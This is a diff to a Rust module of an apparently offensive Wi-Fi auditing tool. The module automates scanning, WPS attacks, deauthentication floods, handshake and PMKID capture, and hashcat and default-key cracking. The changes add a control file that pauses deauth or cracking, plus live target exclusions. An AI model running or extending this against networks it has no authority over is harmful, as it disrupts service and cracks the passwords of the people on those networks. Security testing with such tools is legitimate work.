@@ -1,4 +1,6 @@
-use atlas_core::{ssid_key_candidates, Authorization, AuthorizationBasis, MacAddr};
+use atlas_core::{
+    router_algorithms, ssid_key_candidates, Authorization, AuthorizationBasis, MacAddr,
+};
 use std::collections::HashSet;
 use std::error::Error;
 use std::fs::{self, OpenOptions};
@@ -15,6 +17,7 @@ use wifikit::attacks::wps::{filter_wps_targets, WpsAttack, WpsAttackType, WpsPar
 use wifikit::core::adapter::scan_adapters;
 use wifikit::engine::export::{format_hc22000_eapol, format_hc22000_pmkid};
 use wifikit::pipeline::FrameGate;
+use wifikit::protocol::eapol::HandshakeQuality;
 use wifikit::scanner::{ScanConfig, Scanner};
 use wifikit::store::{Ap as WkAp, FrameStore};
 
@@ -45,6 +48,7 @@ struct HuntStatus {
     phase: String,
     aps: Vec<WkAp>,
     selected: usize,
+    selected_bssids: Vec<[u8; 6]>,
     hash_count: usize,
     pcap_frames: u64,
     pcap_bytes: u64,
@@ -55,9 +59,40 @@ struct HuntStatus {
     wps_success: u32,
     deauth_done: usize,
     deauth_total: usize,
+    deauth_enabled: bool,
+    cracking_enabled: bool,
     hashcat_wordlist: Option<String>,
     hashcat_running: bool,
+    hashcat_started_unix: Option<u64>,
     found: Vec<(String, String, String)>,
+}
+
+fn read_control(path: &Path) -> (bool, bool, Vec<String>) {
+    let Ok(bytes) = fs::read(path) else {
+        return (true, true, Vec::new());
+    };
+    let Ok(value) = serde_json::from_slice::<serde_json::Value>(&bytes) else {
+        return (true, true, Vec::new());
+    };
+    let deauth = value
+        .get("deauth_enabled")
+        .and_then(|v| v.as_bool())
+        .unwrap_or(true);
+    let cracking = value
+        .get("cracking_enabled")
+        .and_then(|v| v.as_bool())
+        .unwrap_or(true);
+    let excluded = value
+        .get("excluded")
+        .and_then(|v| v.as_array())
+        .map(|items| {
+            items
+                .iter()
+                .filter_map(|item| item.as_str().map(str::to_string))
+                .collect()
+        })
+        .unwrap_or_default();
+    (deauth, cracking, excluded)
 }
 
 fn write_state(
@@ -67,7 +102,44 @@ fn write_state(
     excluded: &[String],
     status: &HuntStatus,
 ) {
-    let networks: Vec<_> = status.aps.iter().map(crate::auto::map_ap).collect();
+    let networks: Vec<_> = status
+        .aps
+        .iter()
+        .map(|ap| {
+            let mapped = crate::auto::map_ap(ap);
+            let mut value = serde_json::to_value(&mapped).unwrap_or_else(|_| serde_json::json!({}));
+            if let Some(object) = value.as_object_mut() {
+                let bssid = MacAddr::new(ap.bssid.0);
+                let hints = router_algorithms(&ap.ssid, &bssid);
+                let candidate_count = ssid_key_candidates(&ap.ssid, &bssid).len();
+                let has_handshake = ap.handshake_quality != HandshakeQuality::None || ap.has_pmkid;
+                let excluded_match = excluded.iter().any(|item| {
+                    let value = item.trim().to_lowercase();
+                    value == ap.ssid.to_lowercase() || value == ap.bssid.to_string().to_lowercase()
+                });
+                object.insert("algorithm_hints".to_string(), serde_json::json!(hints));
+                object.insert(
+                    "candidate_count".to_string(),
+                    serde_json::json!(candidate_count),
+                );
+                object.insert(
+                    "has_handshake".to_string(),
+                    serde_json::json!(has_handshake),
+                );
+                object.insert(
+                    "handshake_quality".to_string(),
+                    serde_json::json!(ap.handshake_quality.name()),
+                );
+                object.insert("has_pmkid".to_string(), serde_json::json!(ap.has_pmkid));
+                object.insert("is_excluded".to_string(), serde_json::json!(excluded_match));
+                object.insert(
+                    "is_selected".to_string(),
+                    serde_json::json!(status.selected_bssids.contains(&ap.bssid.0)),
+                );
+            }
+            value
+        })
+        .collect();
     let found: Vec<_> = status
         .found
         .iter()
@@ -99,8 +171,11 @@ fn write_state(
         "wps_success": status.wps_success,
         "deauth_done": status.deauth_done,
         "deauth_total": status.deauth_total,
+        "deauth_enabled": status.deauth_enabled,
+        "cracking_enabled": status.cracking_enabled,
         "hashcat_wordlist": status.hashcat_wordlist,
         "hashcat_running": status.hashcat_running,
+        "hashcat_started_unix": status.hashcat_started_unix,
         "found": found,
     });
     if let Ok(text) = serde_json::to_string(&value) {
@@ -320,12 +395,24 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
     let potfile = opts.output.join("hunt.pot");
     let hash_file = opts.output.join("hunt.hc22000");
     let candidates_file = opts.output.join("candidates.txt");
+    let control_path = opts.output.join("control.json");
+    if !control_path.exists() {
+        let initial = serde_json::json!({
+            "deauth_enabled": true,
+            "cracking_enabled": true,
+            "excluded": opts.exclude,
+        });
+        fs::write(&control_path, serde_json::to_vec(&initial)?)?;
+    }
+    let mut effective_excludes = opts.exclude.clone();
     let mut round: u64 = 0;
     let mut found: Option<Vec<(String, String, String)>> = None;
     let mut hashcat_job: Option<Child> = None;
     let adapter_name = chosen.name.to_string();
     let mut status = HuntStatus {
         hash_count: all_hash_lines.len(),
+        deauth_enabled: true,
+        cracking_enabled: true,
         ..HuntStatus::default()
     };
 
@@ -333,12 +420,35 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
         round += 1;
         status.round = round;
         println!("\n===== HUNT ROUND {round} =====");
+        let (deauth_enabled, cracking_enabled, control_excludes) = read_control(&control_path);
+        effective_excludes.clear();
+        effective_excludes.extend(opts.exclude.iter().cloned());
+        for item in control_excludes {
+            if !effective_excludes.contains(&item) {
+                effective_excludes.push(item);
+            }
+        }
+        status.deauth_enabled = deauth_enabled;
+        status.cracking_enabled = cracking_enabled;
+        if !cracking_enabled {
+            if let Some(mut child) = hashcat_job.take() {
+                let _ = child.kill();
+                let _ = child.wait();
+                append_log(
+                    &log_path,
+                    &format!("round {round}: hashcat stopped by control"),
+                );
+            }
+            status.hashcat_running = false;
+            status.hashcat_started_unix = None;
+        }
         if let Some(child) = hashcat_job.as_mut() {
             match child.try_wait() {
                 Ok(Some(exit_status)) => {
                     println!("Async hashcat finished: {exit_status}");
                     hashcat_job = None;
                     status.hashcat_running = false;
+                    status.hashcat_started_unix = None;
                     let matches = shown_matches(&hash_file, &potfile);
                     if !matches.is_empty() {
                         write_found(&opts.output, &matches)?;
@@ -348,7 +458,7 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                             &opts.output,
                             &opts.scope,
                             &adapter_name,
-                            &opts.exclude,
+                            &effective_excludes,
                             &status,
                         );
                         found = Some(matches);
@@ -359,7 +469,7 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                         &opts.output,
                         &opts.scope,
                         &adapter_name,
-                        &opts.exclude,
+                        &effective_excludes,
                         &status,
                     );
                 }
@@ -368,6 +478,7 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                     println!("Async hashcat wait error: {error}");
                     hashcat_job = None;
                     status.hashcat_running = false;
+                    status.hashcat_started_unix = None;
                 }
             }
         }
@@ -382,10 +493,9 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
         } else {
             aps.clone()
         };
-        if !opts.exclude.is_empty() {
+        if !effective_excludes.is_empty() {
             selected_aps.retain(|ap| {
-                !opts
-                    .exclude
+                !effective_excludes
                     .iter()
                     .any(|excluded| matches_target(ap, excluded))
             });
@@ -394,11 +504,12 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
             "Networks seen={} selected={} excluded={} frames={}",
             aps.len(),
             selected_aps.len(),
-            opts.exclude.len(),
+            effective_excludes.len(),
             store.frame_count()
         );
         status.aps = aps.clone();
         status.selected = selected_aps.len();
+        status.selected_bssids = selected_aps.iter().map(|ap| ap.bssid.0).collect();
         status.hash_count = all_hash_lines.len();
         status.pcap_frames = gate.stats().pcap_frames_written;
         status.pcap_bytes = gate.stats().pcap_bytes_written;
@@ -410,7 +521,7 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
             &opts.output,
             &opts.scope,
             &adapter_name,
-            &opts.exclude,
+            &effective_excludes,
             &status,
         );
         append_log(
@@ -484,7 +595,7 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                     &opts.output,
                     &opts.scope,
                     &adapter_name,
-                    &opts.exclude,
+                    &effective_excludes,
                     &status,
                 );
                 append_log(
@@ -523,7 +634,7 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                 &opts.output,
                 &opts.scope,
                 &adapter_name,
-                &opts.exclude,
+                &effective_excludes,
                 &status,
             );
             if !targets.is_empty() {
@@ -557,7 +668,7 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                     &opts.output,
                     &opts.scope,
                     &adapter_name,
-                    &opts.exclude,
+                    &effective_excludes,
                     &status,
                 );
                 append_log(
@@ -580,7 +691,7 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                         &opts.output,
                         &opts.scope,
                         &adapter_name,
-                        &opts.exclude,
+                        &effective_excludes,
                         &status,
                     );
                     break;
@@ -589,7 +700,7 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
             }
         }
 
-        if !opts.skip_deauth {
+        if !opts.skip_deauth && deauth_enabled {
             println!("Deauth sweep over {} selected APs", selected_aps.len());
             status.phase = "deauth".to_string();
             status.deauth_total = selected_aps.len();
@@ -598,10 +709,27 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                 &opts.output,
                 &opts.scope,
                 &adapter_name,
-                &opts.exclude,
+                &effective_excludes,
                 &status,
             );
             for target in &selected_aps {
+                let (deauth_live, _, live_control_excludes) = read_control(&control_path);
+                if !deauth_live {
+                    println!("Deauth stopped by control");
+                    append_log(
+                        &log_path,
+                        &format!("round {round}: deauth stopped by control"),
+                    );
+                    break;
+                }
+                if opts
+                    .exclude
+                    .iter()
+                    .chain(live_control_excludes.iter())
+                    .any(|excluded| matches_target(target, excluded))
+                {
+                    continue;
+                }
                 let params = DosParams {
                     attack_type: DosType::DeauthFlood,
                     duration: Duration::from_secs(opts.deauth_seconds.max(1)),
@@ -614,6 +742,10 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                 attack.start(shared.clone(), target.clone(), None);
                 let deadline = Instant::now() + Duration::from_secs(opts.deauth_seconds + 2);
                 while !attack.is_done() && Instant::now() < deadline {
+                    if !read_control(&control_path).0 {
+                        attack.signal_stop();
+                        break;
+                    }
                     thread::sleep(Duration::from_millis(80));
                 }
                 if !attack.is_done() {
@@ -631,11 +763,17 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                     &opts.output,
                     &opts.scope,
                     &adapter_name,
-                    &opts.exclude,
+                    &effective_excludes,
                     &status,
                 );
                 shared.unlock_channel();
             }
+        } else if !opts.skip_deauth {
+            println!("Deauth paused by control");
+            append_log(
+                &log_path,
+                &format!("round {round}: deauth paused by control"),
+            );
         }
 
         collect_hash_lines(&store, &mut all_hash_lines, &mut HashSet::new());
@@ -650,10 +788,10 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
             &opts.output,
             &opts.scope,
             &adapter_name,
-            &opts.exclude,
+            &effective_excludes,
             &status,
         );
-        if !sorted_hashes.is_empty() {
+        if cracking_enabled && !sorted_hashes.is_empty() {
             fs::write(&hash_file, format!("{}\n", sorted_hashes.join("\n")))?;
             println!(
                 "Candidate crack pass on {} unique hashes",
@@ -669,7 +807,7 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                     &opts.output,
                     &opts.scope,
                     &adapter_name,
-                    &opts.exclude,
+                    &effective_excludes,
                     &status,
                 );
                 append_log(&log_path, &format!("round {round} FOUND"));
@@ -680,6 +818,12 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                 println!("Starting async hashcat wordlist: {}", wordlist.display());
                 hashcat_job = spawn_wordlist_hashcat(&opts.output, &hash_file, wordlist, &potfile);
                 status.hashcat_running = hashcat_job.is_some();
+                status.hashcat_started_unix = status.hashcat_running.then(|| {
+                    SystemTime::now()
+                        .duration_since(UNIX_EPOCH)
+                        .map(|duration| duration.as_secs())
+                        .unwrap_or(0)
+                });
                 status.hashcat_wordlist = Some(
                     wordlist
                         .file_name()
@@ -690,7 +834,7 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
                     &opts.output,
                     &opts.scope,
                     &adapter_name,
-                    &opts.exclude,
+                    &effective_excludes,
                     &status,
                 );
                 append_log(
@@ -724,7 +868,7 @@ pub fn run(opts: HuntOptions) -> Result<(), Box<dyn Error>> {
         &opts.output,
         &opts.scope,
         &adapter_name,
-        &opts.exclude,
+        &effective_excludes,
         &status,
     );
     scanner.stop();
